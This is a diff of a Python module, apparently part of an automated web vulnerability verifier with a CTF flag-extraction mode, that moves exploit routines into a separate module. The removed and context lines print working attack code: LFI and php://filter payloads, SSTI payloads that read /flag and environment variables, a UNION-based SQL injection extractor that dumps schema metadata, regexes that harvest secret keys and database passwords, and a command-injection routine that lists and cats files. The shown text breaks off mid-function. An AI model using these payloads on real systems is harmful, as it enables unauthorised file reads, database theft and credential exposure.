@@ -21,11 +21,12 @@ import time
 import urllib.parse
 
 try:
-    from . import auth, authz_queue, contracts, l2_primitives, state
+    from . import auth, authz_queue, contracts, ctf_extract, l2_primitives, state
 except ImportError:
     import auth
     import authz_queue
     import contracts
+    import ctf_extract
     import l2_primitives
     import state
 
@@ -48,17 +49,6 @@ _LFI_SAFE_PAYLOADS = (
     "....//....//....//....//etc/passwd",
     "/etc/passwd",
 )
-_LFI_CTF_PAYLOADS = (
-    "/flag",
-    "../../../../flag",
-    "/flag.txt",
-    "../../../../flag.txt",
-    "/app/flag",
-    "/app/flag.txt",
-    "php://filter/convert.base64-encode/resource=/flag",
-    "php://filter/convert.base64-encode/resource=flag.php",
-    "php://filter/convert.base64-encode/resource=index.php",
-)
 _SQLI_DIFF_PAIRS = (
     ("' OR '1'='1", "' AND '1'='2"),
     ('" OR "1"="1', '" AND "1"="2'),
@@ -76,7 +66,7 @@ _SQLI_SECOND_ALGEBRAIC_PAIR = {
     '" OR 1=1-- -': ('" OR 2=2-- -', '" AND 2=3-- -'),
     "' OR 1=1#": ("' OR 2=2#", "' AND 2=3#"),
     '" OR 1=1#': ('" OR 2=2#', '" AND 2=3#'),
-    "admin' OR '1'='1'-- -": ("admin' OR '2'='2'-- -", "admin' AND '2'='3'-- -"),
+    ("admin' OR '1'='1'-- -"): ("admin' OR '2'='2'-- -", "admin' AND '2'='3'-- -"),
     "1 OR 1=1": ("1 OR 2=2", "1 AND 2=3"),
 }
 _SQLI_SAFE_META_PROBES = (
@@ -88,36 +78,8 @@ _SQLI_TIME_PROBES = (
     ("' OR SLEEP(2)-- -", "' OR SLEEP(0)-- -"),
     ("' || pg_sleep(2)-- -", "' || pg_sleep(0)-- -"),
 )
-_SSTI_CTF_PAYLOADS = (
-    "{{config.items()}}",
-    "{{cycler.__init__.__globals__.os.environ}}",
-    "{{cycler.__init__.__globals__.__builtins__.open('/flag').read()}}",
-    "{{request.application.__globals__.__builtins__.open('/flag').read()}}",
-)
 _B64_CHUNK_RE = re.compile(r"\b[A-Za-z0-9+/]{16,4096}={0,2}\b")
 _PARAM_HINT_RE = re.compile(r"(?:missing(?: required)?(?: query| body)? param(?:eter)?|parameter)\s*[:=]?\s*['\"]?([A-Za-z0-9_.-]{1,40})['\"]?", re.I)
-_SOURCE_PARAM_CLUE_RE = re.compile(
-    r"""(?:\$_(?:GET|POST|REQUEST)\s*\[\s*['"]([A-Za-z0-9_.-]{1,40})['"]\s*\]|"""
-    r"""request\.(?:args|form|values|json)\.get\(\s*['"]([A-Za-z0-9_.-]{1,40})['"]|"""
-    r"""\breq\.(?:query|body)\.([A-Za-z0-9_]{1,40})\b)"""
-)
-_SECRET_ASSIGN_RE = re.compile(
-    r"""(?P<name>(?:SECRET_KEY|JWT_SECRET|APP_SECRET|SIGNING_KEY|DB_PASSWORD|DB_PASS|"""
-    r"""DB_USER|DB_DSN|DATABASE_URL|MYSQL_PASSWORD|POSTGRES_PASSWORD|API_KEY|ACCESS_KEY)[A-Z0-9_]*)"""
-    r"""\s*[:=]\s*['"](?P<value>[^'"\r\n]{4,128})['"]""",
-    re.I,
-)
-_INCLUDE_PATH_RE = re.compile(
-    r"""(?:include(?:_once)?|require(?:_once)?|file_get_contents|readfile|fopen)\s*\(?\s*"""
-    r"""['"]([^'"\r\n]{1,120}\.(?:php\d?|phtml|phar|inc|py|rb|pl|txt|json|ya?ml|conf|cfg|ini))['"]""",
-    re.I,
-)
-_GENERIC_FILE_PATH_RE = re.compile(
-    r"""['"]([A-Za-z0-9_./-]{1,120}\.(?:php\d?|phtml|phar|inc|py|rb|pl|txt|json|ya?ml|conf|cfg|ini))['"]""",
-    re.I,
-)
-_L0_SCRIPT_EXT_RE = re.compile(r"\.(?:php\d?|phtml|phar|py|rb|pl|sh|jsp|aspx?|cgi)\Z", re.I)
-_LFI_FILTER_PREFIX = "php://filter/convert.base64-encode/resource="
 _JSON_PARSE_ERR_RE = re.compile(
     r"(?:json(?:decode)?error|failed to decode json|json parse error|invalid json|"
     r"expecting value|unexpected token|malformed json|request body.*json)",
@@ -130,27 +92,6 @@ _SQLI_ERROR_RE = re.compile(
     r"no such column|no such table|unterminated quoted string|syntax error near|near\s+[\"'])",
     re.I,
 )
-_SQLI_CLOSE_PAIRS = (
-    ("'", "-- -"), ("'", "#"),
-    ('"', "-- -"), ('"', "#"),
-    ("')", "-- -"), ("')", "#"),
-    ('")', "-- -"), ('")', "#"),
-    ("1", "-- -"), ("1", "#"),
-)
-_SQLI_META_QUERIES = (
-    ("sqlite",
-     "(SELECT group_concat(name || ':' || sql, ' | ') FROM sqlite_master WHERE type='table')"),
-    ("mysql",
-     "(SELECT GROUP_CONCAT(CONCAT(table_name, ':', column_name) SEPARATOR ' | ') "
-     "FROM information_schema.columns WHERE table_schema=DATABASE())"),
-    ("pgsql",
-     "(SELECT string_agg(table_name || ':' || column_name, ' | ') "
-     "FROM information_schema.columns WHERE table_schema=current_schema())"),
-)
-_SQL_KEYWORDS = frozenset({
-    "primary", "foreign", "unique", "check", "constraint", "key", "create",
-    "table", "select", "from", "where", "index", "default", "null", "not",
-})
 _CMDI_MARKER = "398752"
 _CMDI_SAFE_TEMPLATES = (
     (";", "expr 17 \\* 23456"),
@@ -159,12 +100,15 @@ _CMDI_SAFE_TEMPLATES = (
     (";", "expr${IFS}17${IFS}\\*${IFS}23456"),
     ("|", "expr${IFS}17${IFS}\\*${IFS}23456"),
 )
-_CMDI_SEPARATORS = (";", "|", "||", "&&", "\n")
 _CMDI_FILTER_HINT_RE = re.compile(
     r"(?:blocked|forbidden|filtered|waf|not allowed|command not allowed|illegal|"
     r"hack|attack|malicious|rejected|disallowed|denied)", re.I,
 )
 _XXE_INTERNAL_MARKER = "PARALLAXEINTERNAL77"
+
+# 兼容单测引用的 CTF 解析别名（实现位于 ctf_extract）
+_sql_metadata_candidates = ctf_extract.sql_metadata_candidates
+_same_origin_l0_script_targets = ctf_extract.same_origin_l0_script_targets
 
 
 def deep_verify_enabled() -> bool:
@@ -268,135 +212,6 @@ def _looks_like_json_parse_error(resp) -> bool:
     if st in (400, 422):
         return bool(_JSON_PARSE_ERR_RE.search(str(getattr(resp, "text", None) or "")))
     return False
-
-
-def _extract_file_clues(text: str) -> list[str]:
-    """从响应/源码文本抽取引用到的相对/绝对文件路径（有界去重）。"""
-    if not isinstance(text, str) or not text:
-        return []
-    out = []
-    seen = set()
-    for rx in (_INCLUDE_PATH_RE, _GENERIC_FILE_PATH_RE):
-        for m in rx.finditer(text):
-            raw = str(m.group(1) or "").strip().replace("\\", "/")
-            if not raw or len(raw) > 120 or raw.lower().startswith(("http://", "https://")):
-                continue
-            if raw not in seen:
-                seen.add(raw)
-                out.append(raw)
-            if len(out) >= 12:
-                return out
-    return out
-
-
-def _same_origin_l0_script_targets(task: dict, rundir: str | None) -> list[str]:
-    """从同源 l0_endpoints.json 观测到的脚本路径派生有界候选（basename/相对路径/../ 相对路径）。"""
-    if not rundir or not isinstance(task, dict):
-        return []
-    endpoint = str(task.get("endpoint") or "")
-    origin = contracts.url_origin(endpoint)
-    if not origin:
-        return []
-    try:
-        rows = state.read(rundir, "l0")
-    except Exception:                                             # noqa: BLE001
-        return []
-    if not isinstance(rows, list):
-        return []
-    task_dir = contracts.url_path(endpoint).rsplit("/", 1)[0] or "/"
-    out, seen = [], set()
-
-    def _add(path_s: str) -> None:
-        p = str(path_s or "").strip().replace("\\", "/")
-        if not p:
-            return
-        while p.startswith("./"):
-            p = p[2:]
-        p = p.lstrip("/")
-        if not p or len(p) > 120:
-            return
-        parts = [x for x in p.split("/") if x not in ("", ".")]
-        if not parts or p.count("..") > 2:
-            return
-        p = "/".join(parts)
-        if p not in seen:
-            seen.add(p)
-            out.append(p)
-
-    def _rel(target: str, base_dir: str) -> str:
-        t = [x for x in target.strip("/").split("/") if x]
-        b = [x for x in base_dir.strip("/").split("/") if x]
-        i = 0
-        while i < len(t) and i < len(b) and t[i] == b[i]:
-            i += 1
-        rel = [".."] * (len(b) - i) + t[i:]
-        return "/".join(rel)
-
-    primary: list[str] = []
-    for row in rows:
-        if not isinstance(row, dict):
-            continue
-        url = str(row.get("url") or row.get("endpoint") or "").strip()
-        if not url or contracts.url_origin(url) != origin:
-            continue
-        path = contracts.url_path(url).lstrip("/")
-        if not path or not _L0_SCRIPT_EXT_RE.search(path):
-            continue
-        base = path.rsplit("/", 1)[-1]
-        for cand in (base, path, _rel(path, task_dir)):
-            if cand:
-                before = len(out)
-                _add(cand)
-                if len(out) > before:
-                    primary.append(out[-1])
-
-    # 后端常在文件读取点内部拼接一层或两层子目录（如 templates/、pages/），补充有界 ../ 候选
-    for p in list(primary):
-        if not p.startswith(".."):
-            _add(f"../{p}")
-    for p in list(primary):
-        if not p.startswith(".."):
-            _add(f"../../{p}")
-    return out[:16]
-
-
-def _lfi_ctf_payloads(task: dict, rundir: str | None) -> list[str]:
-    out, seen = [], set()
-
-    def _add(pl: str) -> None:
-        if isinstance(pl, str) and pl and pl not in seen:
-            seen.add(pl)
-            out.append(pl)
-
-    for target in _same_origin_l0_script_targets(task, rundir):
-        _add(_LFI_FILTER_PREFIX + target)
-    for pl in _LFI_CTF_PAYLOADS:
-        _add(pl)
-    return out[:20]
-
-
-def _lfi_relative_dir_prefix(payload: str) -> str:
-    """提取 LFI 探测值（含 php://filter resource=）中生效的 ./ 或 ../ 相对目录前缀。"""
-    s = str(payload or "").strip()
-    if not s:
-        return ""
-    if s.startswith("php://"):
-        marker = "resource="
-        idx = s.find(marker)
-        if idx < 0:
-            return ""
-        s = s[idx + len(marker):]
-    m = re.match(r"^((?:\.\./|\./)+)", s)
-    return m.group(1) if m else ""
-
-
-def _probe_has_ctf_flag(probe: dict, runtime: dict) -> bool:
-    body = str((probe or {}).get("body") or "")
-    if not body:
-        return False
-    return bool(evidence_assert.detect_ctf_flag(
-        body, profile="ctf", flag_regex=(runtime or {}).get("flag_regex"),
-    ))
 
 
 def write_probe_allowed(task: dict | None, mode: str, *, allow_probe: bool | None = None) -> tuple[bool, str]:
@@ -575,16 +390,15 @@ def _update_wm_clues(rundir: str | None, task: dict, *, params=(), body_text: st
             _add_param(m.group(1))
         if not is_ctf:
             continue
-        for cm in _SOURCE_PARAM_CLUE_RE.finditer(txt):
-            _add_param(next((g.strip() for g in cm.groups() if g and g.strip()), ""))
-        for p in _extract_file_clues(txt):
+        ctf_params, ctf_files, ctf_secrets = ctf_extract.extract_ctf_text_clues(txt)
+        for cp in ctf_params:
+            _add_param(cp)
+        for p in ctf_files:
             _add_path(p)
             if len(found_paths) >= 12:
                 break
-        for sm in _SECRET_ASSIGN_RE.finditer(txt):
-            name = str(sm.group("name") or "").strip()
-            val = str(sm.group("value") or "").strip()
-            if not name or not val or (name, val) in recorded_secrets:
+        for name, val in ctf_secrets:
+            if (name, val) in recorded_secrets:
                 continue
             recorded_secrets.add((name, val))
             try:
@@ -1039,283 +853,6 @@ def _is_sqli_error_probe(probe: dict) -> bool:
     return bool(_SQLI_ERROR_RE.search(str((probe or {}).get("body") or "")))
 
 
-_STYLE_SCRIPT_BLOCK_RE = re.compile(r"<(?:style|script)\b[^>]*>.*?</(?:style|script)>", re.I | re.S)
-_URI_SCHEME_PREFIXES = frozenset({
-    "http", "https", "data", "mailto", "javascript", "blob", "about", "tel", "urn", "ws", "wss",
-})
-
-
-def _strip_html_noise_blocks(raw: str) -> str:
-    if not isinstance(raw, str) or not raw:
-        return ""
-    return _STYLE_SCRIPT_BLOCK_RE.sub(" ", html.unescape(raw))
-
-
-def _sql_metadata_candidates(
-    body: str, *, max_tables: int = 5, baseline_body: str = "",
-) -> list[tuple[str, str]]:
-    """从元数据查询响应解析 (table, column)：扣减基线 HTML/CSS 噪声，支持标准视图与 SQLite CREATE 语句。"""
-    if not isinstance(body, str) or not body:
-        return []
-    text = _strip_html_noise_blocks(body)
-    baseline_pairs: set[tuple[str, str]] = set()
-    if isinstance(baseline_body, str) and baseline_body:
-        base_text = _strip_html_noise_blocks(baseline_body)
-        for bm in re.finditer(r"\b([A-Za-z_][A-Za-z0-9_]{0,40})\s*:\s*([A-Za-z_][A-Za-z0-9_]{0,40})\b", base_text):
-            baseline_pairs.add((bm.group(1).lower(), bm.group(2).lower()))
-
-    table_cols: dict[str, list[str]] = {}
-
-    def _add(table, col, *, from_ddl: bool = False) -> None:
-        t = str(table or "").strip()
-        c = str(col or "").strip()
-        if not re.fullmatch(r"[A-Za-z_][A-Za-z0-9_]{0,40}", t):
-            return
-        if not re.fullmatch(r"[A-Za-z_][A-Za-z0-9_]{0,40}", c):
-            return
-        tl, cl = t.lower(), c.lower()
-        if tl in _SQL_KEYWORDS or cl in _SQL_KEYWORDS:
-            return
-        if not from_ddl:
-            if tl in _URI_SCHEME_PREFIXES:
-                return
-            if (tl, cl) in baseline_pairs:
-                return
-        cols = table_cols.setdefault(t, [])
-        if c not in cols:
-            cols.append(c)
-
-    for m in re.finditer(r"\b([A-Za-z_][A-Za-z0-9_]{0,40})\s*:\s*([A-Za-z_][A-Za-z0-9_]{0,40})\b", text):
-        _add(m.group(1), m.group(2), from_ddl=False)
-
-    for m in re.finditer(
-        r"CREATE\s+TABLE\s+(?:IF\s+NOT\s+EXISTS\s+)?[`\"\[]?([A-Za-z_][A-Za-z0-9_]*)[`\"\]]?\s*\(",
-        text, re.I,
-    ):
-        table = m.group(1)
-        start = m.end() - 1
-        depth, end = 0, None
-        for idx in range(start, min(len(text), start + 4000)):
-            ch = text[idx]
-            if ch == "(":
-                depth += 1
-            elif ch == ")":
-                depth -= 1
-                if depth == 0:
-                    end = idx
-                    break
-        if end is None:
-            continue
-        inner = text[start + 1:end]
-        parts, cur, d = [], [], 0
-        for ch in inner:
-            if ch == "(":
-                d += 1
-            elif ch == ")":
-                d = max(0, d - 1)
-            if ch == "," and d == 0:
-                parts.append("".join(cur))
-                cur = []
-            else:
-                cur.append(ch)
-        if cur:
-            parts.append("".join(cur))
-        for part in parts:
-            part = part.strip()
-            if not part:
-                continue
-            m2 = re.match(r"""[`"\[]?([A-Za-z_][A-Za-z0-9_]*)[`"\]]?\s+""", part)
-            if m2:
-                _add(table, m2.group(1), from_ddl=True)
-    if not table_cols:
-        return []
-    tier0_re = re.compile(r"(?:flag|secret|token|pass|pwd|cred|key|priv)", re.I)
-    tier1_re = re.compile(r"(?:auth|session|config|admin|note|content|message|data|value|text)", re.I)
-    scored, order = [], 0
-    for table, cols in table_cols.items():
-        for col in cols:
-            if tier0_re.search(col):
-                sens = 0
-            elif tier1_re.search(col):
-                sens = 1
-            elif tier0_re.search(table) or tier1_re.search(table):
-                sens = 2
-            else:
-                sens = 3
-            scored.append((sens, order, table, col))
-            order += 1
-    scored.sort()
-    out, tables, per_table = [], [], {}
-    for _, _, table, col in scored:
-        if table not in tables:
-            if len(tables) >= max_tables:
-                continue
-            tables.append(table)
-        if per_table.get(table, 0) >= 2:
-            continue
-        per_table[table] = per_table.get(table, 0) + 1
-        out.append((table, col))
-        if len(out) >= 10:
-            break
-    return out
-
-
-def _sqli_union_extract(
-    task: dict,
-    runtime: dict,
-    mode: str,
-    *,
-    endpoint: str,
-    method: str,
-    param: str,
-    base_probe: dict | None,
-    attempts_out: list[dict] | None,
-) -> dict | None:
-    """ctf_extract 通用 UNION 提取器：动态列数 + 标准元数据查表 + 精确列数读取（<=28 次探测）。"""
-    if mode != "ctf_extract":
-        return None
-    rundir = runtime.get("rundir")
-    req_fn, audit_fn = runtime["request_fn"], runtime["audit_fn"]
-    budget = [28]
-
-    def _send(value: str, phase: str):
-        if budget[0] <= 0:
-            return None
-        budget[0] -= 1
-        return _send_probe(
-            req_fn, audit_fn, rundir, task,
-            method=method, endpoint=endpoint, param=param,
-            value=value, source="deep_verify:sqli_union", phase=phase,
-        )
-
-    pair = None
-    fallback_pair = None
-    close_pairs = list(_SQLI_CLOSE_PAIRS)
-    cvec = _load_confirmed_vector(task, rundir, expected_attack="sqli")
-    cv_pref = cvec.get("close_prefix")
-    cv_suff = cvec.get("close_suffix")
-    if isinstance(cv_pref, str) and cv_pref:
-        preferred = [
-            cp for cp in close_pairs
-            if cp[0] == cv_pref and (not cv_suff or cp[1] == cv_suff)
-        ] + [cp for cp in close_pairs if cp[0] == cv_pref]
-        seen_cp = set()
-        ordered_cp = []
-        for cp in preferred + close_pairs:
-            if cp not in seen_cp:
-                seen_cp.add(cp)
-                ordered_cp.append(cp)
-        close_pairs = ordered_cp
-    for prefix, suffix in close_pairs:
-        if budget[0] <= 0:
-            break
-        val = prefix + " OR 1=1" + suffix
-        pr = _send(val, "union_closure")
-        if pr is None or _is_sqli_error_probe(pr):
-            continue
-        if fallback_pair is None:
-            fallback_pair = (prefix, suffix)
-        changed = True
-        if isinstance(base_probe, dict):
-            changed = (
-                pr.get("status") != base_probe.get("status")
-                or pr.get("body") != base_probe.get("body")
-            )
-        if changed:
-            pair = (prefix, suffix)
-            break
-    if pair is None:
-        pair = fallback_pair
-    if pair is None:
-        return None
-    prefix, suffix = pair
-
-    page_noise_body = str((base_probe or {}).get("body") or "")
-
-    def _col_probe_val(cand_n: int) -> str:
-        return prefix + " UNION SELECT " + ",".join(["NULL"] * cand_n) + suffix
-
-    n = None
-    chosen_probe = None
-    for cand_n in range(1, 9):
-        if budget[0] <= 0:
-            break
-        val = _col_probe_val(cand_n)
-        pr = _send(val, "union_columns")
-        if pr is None or _is_sqli_error_probe(pr):
-            continue
-        n = cand_n
-        chosen_probe = pr
-        break
-    if n is None:
-        return None
-    if not page_noise_body and chosen_probe is not None:
-        page_noise_body = str(chosen_probe.get("body") or "")
-
-    k = None
-    markers = ["parallax_col_%d" % idx for idx in range(1, n + 1)]
-    val = prefix + " UNION SELECT " + ",".join("'%s'" % m for m in markers) + suffix
-    pr = _send(val, "union_echo")
-    if pr is not None:
-        if not page_noise_body:
-            page_noise_body = str(pr.get("body") or "")
-        visible = _scrub_sqli_echo(pr["body"], val)
-        visible_cols = [idx for idx, marker in enumerate(markers, 1) if marker in visible]
-        if visible_cols:
-            # 多列同时可见时优先选择非首列（避免常见首列整型主键类型冲突）
-            k = next((idx for idx in visible_cols if idx > 1), visible_cols[0])
-    if k is None and pr is not None:
-        for idx in range(1, n + 1):
-            if budget[0] <= 0:
-                break
-            cols = ["NULL"] * n
-            cols[idx - 1] = "'parallax_echo_probe'"
-            val2 = prefix + " UNION SELECT " + ",".join(cols) + suffix
-            pr2 = _send(val2, "union_echo_col")
-            if pr2 is not None and "parallax_echo_probe" in _scrub_sqli_echo(pr2["body"], val2):
-                k = idx
-                pr = pr2
-                break
-    if k is None:
-        k = 1
-
-    candidates: list[tuple[str, str]] = []
-    for _dialect, query in _SQLI_META_QUERIES:
-        if budget[0] <= 0:
-            break
-        cols = ["NULL"] * n
-        cols[k - 1] = query
-        val = prefix + " UNION SELECT " + ",".join(cols) + suffix
-        pr = _send(val, "union_meta")
-        if pr is None or _is_sqli_error_probe(pr):
-            continue
-        parsed = _sql_metadata_candidates(pr["body"], baseline_body=page_noise_body)
-        if parsed:
-            candidates = parsed
-            break
-    if not candidates:
-        return None
-
-    for table, col in candidates:
-        if budget[0] <= 0:
-            break
-        cols = ["NULL"] * n
-        cols[k - 1] = "%s.%s" % (table, col)
-        val = prefix + " UNION SELECT " + ",".join(cols) + " FROM " + table + suffix
-        pr = _send(val, "union_read")
-        if pr is None or not _probe_has_ctf_flag(pr, runtime):
-            continue
-        finding, _ = _assess_and_commit(
-            task, runtime, attack="sqli", assert_kind="sqli", mode=mode,
-            endpoint=endpoint, method=method, probe=pr,
-            title=f"SQL 注入（通用元数据提取）：{endpoint} 参数 {param}",
-            source_tag="sqli_union", param=param, attempts_out=attempts_out,
-        )
-        if finding is not None:
-            return finding
-    return None
-
-
 def _load_confirmed_vector(task: dict, rundir: str | None, *, expected_attack: str) -> dict:
     """读取同任务/工作记忆中已证实的注入通道向量（零外部信任，严格类型过滤）。"""
     out: dict[str, str] = {}
@@ -1590,12 +1127,17 @@ def _verify_sqli(task: dict, runtime: dict, mode: str, *, attempts_out: list[dic
                     best_safe_finding = best_safe_finding or finding
                     break
 
-        # 2. 仅 ctf_extract 档位继续尝试夺旗读取探测
+        # 2. 仅 ctf_extract 档位委托 ctf_extract 模块执行夺旗读取探测
         if mode == "ctf_extract":
-            union_finding = _sqli_union_extract(
+            union_finding = ctf_extract.sqli_union_extract(
                 task, runtime, mode,
                 endpoint=endpoint, method=method, param=param,
                 base_probe=base, attempts_out=attempts_out,
+                send_probe_fn=_send_probe,
+                assess_and_commit_fn=_assess_and_commit,
+                load_confirmed_vector_fn=_load_confirmed_vector,
+                is_sqli_error_fn=_is_sqli_error_probe,
+                scrub_sqli_echo_fn=_scrub_sqli_echo,
             )
             if union_finding is not None:
                 if _is_goal_satisfied(union_finding, mode):
@@ -1675,24 +1217,17 @@ def _verify_ssti(task: dict, runtime: dict, mode: str, *, attempts_out: list[dic
                     break
 
         if mode == "ctf_extract":
-            for pl in _SSTI_CTF_PAYLOADS:
-                probe = _send_probe(
-                    req_fn, audit_fn, rundir, task,
-                    method=method, endpoint=endpoint, param=param,
-                    value=pl, source="deep_verify:ssti_ctf", phase="ctf_extract",
-                )
-                if probe is None:
-                    continue
-                _update_wm_clues(rundir, task, body_text=probe["body"], mode=mode)
-                finding, _ = _assess_and_commit(
-                    task, runtime, attack="ssti", mode=mode, endpoint=endpoint, method=method,
-                    probe=probe, title=f"SSTI（CTF 提取）：{endpoint} 参数 {param}",
-                    source_tag="ssti_ctf", attempts_out=attempts_out,
-                )
-                if finding is not None:
-                    if _is_goal_satisfied(finding, mode):
-                        return finding
-                    best_safe_finding = best_safe_finding or finding
+            best_safe_finding, satisfied = ctf_extract.ssti_ctf_extract(
+                task, runtime, mode,
+                endpoint=endpoint, method=method, param=param,
+                best_safe_finding=best_safe_finding, attempts_out=attempts_out,
+                send_probe_fn=_send_probe,
+                update_wm_clues_fn=_update_wm_clues,
+                assess_and_commit_fn=_assess_and_commit,
+                is_goal_satisfied_fn=_is_goal_satisfied,
+            )
+            if satisfied:
+                return best_safe_finding
 
     if best_safe_finding is not None:
         return best_safe_finding
@@ -1712,7 +1247,7 @@ def _verify_lfi(task: dict, runtime: dict, mode: str, *, attempts_out: list[dict
     skip_safe = bool(mode == "ctf_extract" and task.get("_skip_safe_proof") is True)
     payloads = [] if skip_safe else list(_LFI_SAFE_PAYLOADS)
     if mode == "ctf_extract":
-        payloads += _lfi_ctf_payloads(task, rundir)
+        payloads += ctf_extract.lfi_ctf_payloads(task, rundir)
     last_reason = "no_file_signature"
     best_safe_finding = None
 
@@ -1752,28 +1287,14 @@ def _verify_lfi(task: dict, runtime: dict, mode: str, *, attempts_out: list[dict
                     return finding
                 best_safe_finding = best_safe_finding or finding
             if mode == "ctf_extract" and depth == 0 and followups < 4:
-                rel_prefix = _lfi_relative_dir_prefix(pl)
-                for path in clue_paths or ():
-                    target = str(path or "").strip()
-                    if not target:
-                        continue
-                    cand_paths = [target]
-                    if (
-                        rel_prefix
-                        and not target.startswith(("/", "./", "../", "php://", "file://"))
-                    ):
-                        cand_paths.append(rel_prefix + target)
-                    for cand in cand_paths:
-                        follow_pl = cand if cand.startswith("php://") else (_LFI_FILTER_PREFIX + cand)
-                        if follow_pl in seen_values or follow_pl in queued_values:
-                            continue
-                        queued_values.add(follow_pl)
-                        queue.append((follow_pl, 1))
-                        followups += 1
-                        if followups >= 4:
-                            break
-                    if followups >= 4:
-                        break
+                followups = ctf_extract.lfi_enqueue_ctf_followups(
+                    pl, clue_paths,
+                    seen_values=seen_values,
+                    queued_values=queued_values,
+                    queue=queue,
+                    followups=followups,
+                    max_followups=4,
+                )
 
     if best_safe_finding is not None:
         return best_safe_finding
@@ -2010,51 +1531,6 @@ def _cmdi_filter_hint(probe: dict) -> bool:
     return bool(_CMDI_FILTER_HINT_RE.search(str((probe or {}).get("body") or "")))
 
 
-def _cmdi_target_paths(task: dict, rundir: str | None) -> list[str]:
-    out, seen = [], set()
-
-    def _add(raw) -> None:
-        p = str(raw or "").strip().replace("\\", "/")
-        if not p or len(p) > 80:
-            return
-        if not re.fullmatch(r"[A-Za-z0-9_./-]{1,80}", p) or p.startswith("-"):
-            return
-        if p not in seen:
-            seen.add(p)
-            out.append(p)
-
-    if rundir:
-        try:
-            wm = state.get_task_working_memory(rundir, state.root_task_id_of(task))
-            if isinstance(wm, dict):
-                for p in (wm.get("known_paths") or ()):
-                    _add(p)
-        except Exception:                                         # noqa: BLE001
-            pass
-    for p in _same_origin_l0_script_targets(task, rundir):
-        _add(p)
-    return out[:6]
-
-
-def _cmdi_parse_listing(body: str, *, limit: int = 3) -> list[str]:
-    out, seen = [], set()
-    for line in re.split(r"[\r\n]+", str(body or "")):
-        for tok in re.split(r"\s+", line.strip()):
-            t = tok.strip("[]*|,;:\"'<>()")
-            if not t or t in (".", "..", "total") or t.startswith("-"):
-                continue
-            if not re.fullmatch(r"[A-Za-z0-9_.-]{1,40}", t) or t in seen:
-                continue
-            if re.search(r"\.[A-Za-z0-9]{1,8}\Z", t) or re.search(
-                r"(?:flag|secret|key|token|pass|config|note|data|readme|source|app)", t, re.I,
-            ):
-                seen.add(t)
-                out.append(t)
-                if len(out) >= limit:
-                    return out
-    return out
-
-
 def _verify_cmdi(task: dict, runtime: dict, mode: str, *, attempts_out: list[dict] | None) -> dict | None:
     endpoint = str(task.get("endpoint") or "")
     method = str(task.get("method") or "GET").upper()
@@ -2133,94 +1609,19 @@ def _verify_cmdi(task: dict, runtime: dict, mode: str, *, attempts_out: list[dic
                 break
 
         if mode == "ctf_extract" and (best_safe_finding is not None or saw_filter_hint or skip_safe):
-            seps = list(_CMDI_SEPARATORS)
-            if isinstance(working_sep, str) and working_sep:
-                if working_sep in seps:
-                    seps.remove(working_sep)
-                seps.insert(0, working_sep)
-            base_spaces = [" ", "${IFS}", "$IFS$9"]
-            if isinstance(working_space, str) and working_space:
-                if working_space in base_spaces:
-                    base_spaces.remove(working_space)
-                base_spaces.insert(0, working_space)
-            pref_sp = base_spaces[0]
-            budget = [36]
-
-            def _ext_send(value: str, phase: str):
-                if budget[0] <= 0:
-                    return None
-                budget[0] -= 1
-                return _send_probe(
-                    req_fn, audit_fn, rundir, task,
-                    method=method, endpoint=endpoint, param=param,
-                    value=value, source="deep_verify:cmdi_extract", phase=phase,
-                )
-
-            targets = _cmdi_target_paths(task, rundir)
-            tried_targets = set()
-            follow_index = 0
-            if not targets:
-                for listing_cmd in ("ls", f"ls{pref_sp}.."):
-                    for sep in seps[:3]:
-                        pr = _ext_send(sep + listing_cmd, "list_dir")
-                        if pr is None:
-                            continue
-                        if _cmdi_filter_hint(pr):
-                            continue
-                        parsed = _cmdi_parse_listing(pr["body"], limit=3)
-                        if parsed:
-                            for item in parsed:
-                                if item not in targets:
-                                    targets.append(item)
-                            break
-                    if targets:
-                        break
-
-            while follow_index < len(targets) and budget[0] > 0 and len(tried_targets) < 8:
-                target = targets[follow_index]
-                follow_index += 1
-                if target in tried_targets:
-                    continue
-                tried_targets.add(target)
-                clue_paths = []
-                for sep in seps:
-                    spaces = list(base_spaces)
-                    executed = False
-                    for space in spaces:
-                        if budget[0] <= 0:
-                            break
-                        payload = sep + "cat" + space + target
-                        pr = _ext_send(payload, "read_target")
-                        if pr is None:
-                            continue
-                        if _probe_has_ctf_flag(pr, runtime):
-                            finding, _ = _assess_and_commit(
-                                task, runtime, attack="cmdi", assert_kind="cmdi", mode=mode,
-                                endpoint=endpoint, method=method, probe=pr,
-                                title=f"命令注入（受控只读提取）：{endpoint} 参数 {param}",
-                                source_tag="cmdi_extract", param=param, attempts_out=attempts_out,
-                            )
-                            if finding is not None:
-                                if _is_goal_satisfied(finding, mode):
-                                    return finding
-                                best_safe_finding = best_safe_finding or finding
-                                return best_safe_finding
-                        if _cmdi_filter_hint(pr):
-                            continue
-                        st = pr.get("status")
-                        if isinstance(st, int) and st >= 400:
-                            continue
-                        if pr.get("body"):
-                            clue_paths = _update_wm_clues(
-                                rundir, task, body_text=pr["body"], mode=mode,
-                            )
-                            executed = True
-                            break
-                    if executed:
-                        break
-                for p in (clue_paths or ())[:2]:
-                    if isinstance(p, str) and p and p not in targets and len(targets) < 8:
-                        targets.append(p)
+            best_safe_finding, satisfied = ctf_extract.cmdi_ctf_extract(
+                task, runtime, mode,
+                endpoint=endpoint, method=method, param=param,
+                working_sep=working_sep, working_space=working_space,
+                best_safe_finding=best_safe_finding, attempts_out=attempts_out,
+                send_probe_fn=_send_probe,
+                cmdi_filter_hint_fn=_cmdi_filter_hint,
+                update_wm_clues_fn=_update_wm_clues,
+                assess_and_commit_fn=_assess_and_commit,
+                is_goal_satisfied_fn=_is_goal_satisfied,
+            )
+            if satisfied:
+                return best_safe_finding
 
     if best_safe_finding is not None:
         return best_safe_finding
@@ -2390,100 +1791,22 @@ def _verify_xxe(task: dict, runtime: dict, mode: str, *, attempts_out: list[dict
             break
 
     if mode == "ctf_extract":
-        targets, seen_targets = [], set()
-
-        def _add_target(raw) -> None:
-            t = str(raw or "").strip()
-            if t and t not in seen_targets:
-                seen_targets.add(t)
-                targets.append(t)
-
-        def _target_variants(raw_path) -> list[str]:
-            p = str(raw_path or "").strip()
-            if not p or len(p) > 160:
-                return []
-            if p.startswith(("php://", "file://")):
-                return [p]
-            out = [_LFI_FILTER_PREFIX + p, p]
-            if p.startswith("/"):
-                out.append("file://" + p)
-            return out
-
-        for script in _same_origin_l0_script_targets(task, rundir):
-            for cand in _target_variants(script):
-                _add_target(cand)
-        if rundir:
-            try:
-                wm = state.get_task_working_memory(rundir, state.root_task_id_of(task))
-                if isinstance(wm, dict):
-                    for p in (wm.get("known_paths") or ()):
